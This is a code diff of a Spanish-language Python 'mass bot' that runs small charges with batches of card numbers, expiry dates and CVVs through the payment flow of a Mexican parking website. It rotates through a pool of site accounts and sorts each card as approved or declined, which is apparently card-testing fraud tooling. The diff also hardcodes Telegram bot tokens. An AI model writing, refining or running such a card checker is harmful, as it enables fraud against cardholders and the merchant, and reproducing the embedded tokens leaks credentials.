@@ -12,7 +12,7 @@ from bs4 import BeautifulSoup
 
 # --- CONFIGURACIÓN FINAL PARK INDE ---
 BOT_TOKEN = os.getenv(
-    "BOT_TOKEN", "9254046783:AAHqk2QMNCHzw4AGF_EMcgVTDe1k8kkwMgM"
+    "BOT_TOKEN", "8683769348:AAHfqc_ZRJj_tfALTGt3uMBDoiZeuoYK-OY"
 )
 DOMAIN = "https://park.inde.com.mx"
 MAX_WORKERS = 5
@@ -53,7 +53,7 @@ def detectar_banco_por_bin(tarjeta_raw):
     if digitos.startswith("4"):
         return "VISA CARD 🇲🇽"
     if digitos[:2] in ("51", "52", "53", "54", "55") or (
-        2221 <= int(digitos[:4]) <= 2720
+        len(digitos) >= 4 and 2221 <= int(digitos[:4]) <= 2720
     ):
         return "MASTERCARD 🇲🇽"
     if digitos.startswith(("34", "37")):
@@ -120,6 +120,15 @@ class ParkINDEMassBot:
             headers["X-XSRF-Token"] = token
         return headers
 
+    def _limpiar_mensaje_respuesta(self, texto_raw):
+        limpio = re.sub(r"\s+", " ", str(texto_raw or "")).strip()
+        if not limpio:
+            return "Sin respuesta del servidor."
+        match_msg = re.search(r'"?message"?\s*:\s*"([^"]+)"', limpio)
+        if match_msg:
+            return match_msg.group(1).strip()
+        return limpio[:150]
+
     def charge_card_via_web_flow(self, carta, mes, ano, cvv, importe=50):
         acct = self._next_acct()
         banco = detectar_banco_por_bin(carta)
@@ -128,7 +137,7 @@ class ParkINDEMassBot:
         if not acct:
             return {
                 "estado_oper": "error",
-                "mensaje_servicio": "Pool agotado",
+                "mensaje_servicio": "Pool agotado.",
                 "duracion_seg": 0.0,
                 "tarjetacuatro": ult4,
                 "monto": importe,
@@ -214,6 +223,8 @@ class ParkINDEMassBot:
                 r_resul.text[:150].replace("\n", " "),
             )
 
+            texto_limpio = self._limpiar_mensaje_respuesta(r_resul.text)
+
             if r_resul.status_code == 200 and (
                 "exitoso" in r_resul.text.lower()
                 or "confirma" in r_resul.text.lower()
@@ -222,13 +233,13 @@ class ParkINDEMassBot:
                 rep_msg = "Pago confirmado por sistema."
             elif "error" in r_resul.text.lower() or r_resul.status_code >= 400:
                 status = "failed"
-                rep_msg = r_resul.text.strip()[:150]
+                rep_msg = texto_limpio
             else:
                 status = "unknown"
                 rep_msg = (
                     "Estado no claro."
-                    if len(r_resul.text) < 10
-                    else r_resul.text.strip()[:100]
+                    if len(r_resul.text.strip()) < 10
+                    else texto_limpio[:100]
                 )
 
         except Exception as exep:
